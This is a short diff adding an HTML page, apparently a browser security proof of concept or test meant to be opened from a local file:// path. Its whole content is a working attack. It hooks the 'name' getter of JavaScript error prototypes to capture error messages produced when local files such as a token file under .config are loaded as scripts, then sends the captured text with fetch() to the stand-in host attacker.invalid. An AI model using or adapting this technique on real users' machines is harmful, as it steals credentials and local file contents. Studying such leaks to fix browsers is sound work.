@@ -1,0 +1,12 @@
+<!-- open as a local page: ./h leak-error.html file://DIR/leak-error.html -->
+<script>
+var seen = [];
+for (const C of [ReferenceError, SyntaxError])
+  Object.defineProperty(C.prototype, 'name', { get() { seen.push(String(this.message)); return C.name; }, configurable: true });
+</script>
+<script src="home/.config/token"></script>
+<script src="home/ini"></script>
+<script>
+console.log('captured: ' + JSON.stringify(seen));
+fetch('http://attacker.invalid/?k=' + encodeURIComponent(seen.join('|'))).catch(function () {});
+</script>
